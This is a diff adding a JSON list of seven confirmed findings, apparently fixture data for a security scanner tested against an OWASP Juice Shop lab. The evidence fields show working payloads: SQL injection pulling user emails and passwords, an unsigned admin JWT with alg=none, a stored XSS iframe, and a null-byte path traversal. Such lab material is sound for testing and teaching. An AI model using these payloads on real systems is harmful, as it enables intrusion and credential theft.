@@ -1,0 +1,91 @@
+[
+  {
+    "id": 101,
+    "finding_id": "101",
+    "name": "SQL injection in product search (UNION SELECT)",
+    "vulnclass": "sql-injection",
+    "severity": "critical",
+    "status": "confirmed",
+    "summary": "The q parameter is concatenated into the SQLite query; a UNION SELECT returns rows from Users.",
+    "evidence": "GET /rest/products/search?q=test'))%20UNION%20SELECT%20id,email,password,1,1,1,1,1,1%20FROM%20Users--\n200 OK, 3 rows returned",
+    "traffic_bindings": [
+      {"snapshot": {"method": "GET", "url": "http://juice-shop.lab:3000/rest/products/search?q=test"}}
+    ]
+  },
+  {
+    "id": 102,
+    "finding_id": "102",
+    "name": "JWT accepted with alg=none",
+    "vulnclass": "jwt",
+    "severity": "critical",
+    "status": "confirmed",
+    "summary": "A token with alg none and no signature is accepted by the API.",
+    "evidence": "GET /rest/user/whoami\nAuthorization: Bearer eyJhbGciOiJub25lIn0.eyJlbWFpbCI6ImFkbWluIn0.",
+    "traffic_bindings": [
+      {"snapshot": {"method": "GET", "url": "http://juice-shop.lab:3000/rest/user/whoami"}}
+    ]
+  },
+  {
+    "id": 103,
+    "finding_id": "103",
+    "name": "Stored XSS via product review",
+    "vulnclass": "stored-xss",
+    "severity": "high",
+    "status": "confirmed",
+    "summary": "A review body is persisted unencoded and rendered in the admin product page.",
+    "evidence": "PUT /rest/products/1/reviews with message <iframe src=\"javascript:alert(`xss`)\">",
+    "traffic_bindings": [
+      {"snapshot": {"method": "PUT", "url": "http://juice-shop.lab:3000/rest/products/1/reviews"}}
+    ]
+  },
+  {
+    "id": 104,
+    "finding_id": "104",
+    "name": "Directory traversal in /ftp file server",
+    "vulnclass": "path-traversal",
+    "severity": "high",
+    "status": "confirmed",
+    "summary": "The poison null byte bypasses the extension filter and reads arbitrary files.",
+    "evidence": "GET /ftp/coupons_2013.md.bak%00.pdf -> 200, backup contents",
+    "traffic_bindings": [
+      {"snapshot": {"method": "GET", "url": "http://juice-shop.lab:3000/ftp/coupons_2013.md.bak"}}
+    ]
+  },
+  {
+    "id": 105,
+    "finding_id": "105",
+    "name": "Prometheus metrics exposed unauthenticated",
+    "vulnclass": "exposed-metrics",
+    "severity": "medium",
+    "status": "confirmed",
+    "summary": "The metrics endpoint is reachable without authentication.",
+    "evidence": "GET /metrics -> 200 text/plain; process and HTTP counters",
+    "traffic_bindings": [
+      {"snapshot": {"method": "GET", "url": "http://juice-shop.lab:3000/metrics"}}
+    ]
+  },
+  {
+    "id": 106,
+    "finding_id": "106",
+    "name": "Missing TLS and HSTS on the frontend",
+    "vulnclass": "transport-security",
+    "severity": "low",
+    "status": "confirmed",
+    "summary": "The service is served over HTTP only; no HSTS header is returned.",
+    "evidence": "GET / -> 200, scheme http, no Strict-Transport-Security header",
+    "traffic_bindings": [
+      {"snapshot": {"method": "GET", "url": "http://juice-shop.lab:3000/"}}
+    ]
+  },
+  {
+    "id": 107,
+    "finding_id": "107",
+    "name": "Outdated sanitize-html 1.4.2 in use",
+    "vulnclass": "vulnerable-component",
+    "severity": "medium",
+    "status": "confirmed",
+    "summary": "The product page ships sanitize-html 1.4.2, affected by a known bypass.",
+    "evidence": "package.json: sanitize-html 1.4.2",
+    "traffic_bindings": []
+  }
+]
